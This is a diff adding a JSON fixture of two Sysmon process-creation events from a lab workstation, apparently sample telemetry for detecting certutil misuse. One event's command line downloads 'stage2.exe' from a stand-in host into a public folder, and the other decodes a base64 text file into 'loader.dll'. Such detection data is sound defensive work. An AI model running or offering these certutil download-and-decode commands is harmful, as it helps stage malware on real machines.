@@ -1,0 +1,30 @@
+[
+  {
+    "_comment": "Second-stage download straight into a world-writable directory.",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Computer": "WKSTN-07.lab.local",
+    "UtcTime": "2026-06-14 09:20:33.117",
+    "ProcessId": 7150,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "OriginalFileName": "CertUtil.exe",
+    "CommandLine": "certutil.exe -urlcache -split -f http://192.0.2.44:8080/stage2.exe C:\\Users\\Public\\Downloads\\svc.exe",
+    "User": "LAB\\azim",
+    "IntegrityLevel": "Medium",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+  },
+  {
+    "_comment": "Decoding a base64 blob that arrived as a .txt into a DLL.",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Computer": "WKSTN-07.lab.local",
+    "UtcTime": "2026-06-14 09:21:02.884",
+    "ProcessId": 7166,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "OriginalFileName": "CertUtil.exe",
+    "CommandLine": "certutil -decode C:\\Users\\azim\\AppData\\Local\\Temp\\readme.txt C:\\Users\\azim\\AppData\\Local\\Temp\\loader.dll",
+    "User": "LAB\\azim",
+    "IntegrityLevel": "Medium",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+  }
+]
